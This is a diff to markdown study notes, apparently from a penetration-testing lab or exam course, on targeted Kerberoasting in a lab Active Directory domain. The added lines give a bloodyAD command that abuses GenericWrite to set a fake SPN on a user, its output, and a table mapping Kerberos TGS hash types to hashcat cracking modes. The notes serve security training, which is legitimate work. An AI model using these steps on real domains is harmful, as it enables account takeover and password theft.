@@ -241,7 +241,8 @@ TUSER=d.miller
 #### GenericWrite
 
 ```
-
+bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP set object $TUSER servicePrincipalName -v "fake/spn.$DOMAIN"
+[+] d.miller's servicePrincipalName has been updated
 
 ```
 
@@ -283,5 +284,11 @@ $krb5tgs$18$d.miller$ORION.LOCAL$*orion.local/d.miller*$5e1625823ca7fc8cd47d286b
 **Try youself**
 ## Takeaway 
 
+#### In this lab. The kerb.txt is not cracked in 13100. There will be different modes in the exam
 
+```
+- `$krb5tgs$23$` 对应 `-m 13100`
+- `$krb5tgs$18$` 对应 `-m 19700`
+- `$krb5tgs$17$` 对应 `-m 19600`
+```
 ## References
